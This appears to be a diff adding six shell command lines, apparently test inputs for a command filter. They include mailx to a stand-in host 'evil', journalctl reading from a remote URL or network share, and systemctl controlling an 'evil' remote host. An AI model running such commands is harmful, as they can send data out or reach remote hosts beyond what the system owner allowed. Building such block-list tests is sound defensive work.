@@ -1,0 +1,6 @@
+mailx a@evil
+systemd-cat x
+journalctl --url http://evil
+journalctl -D //evil/share
+systemctl -H evil status
+systemctl --host evil status x
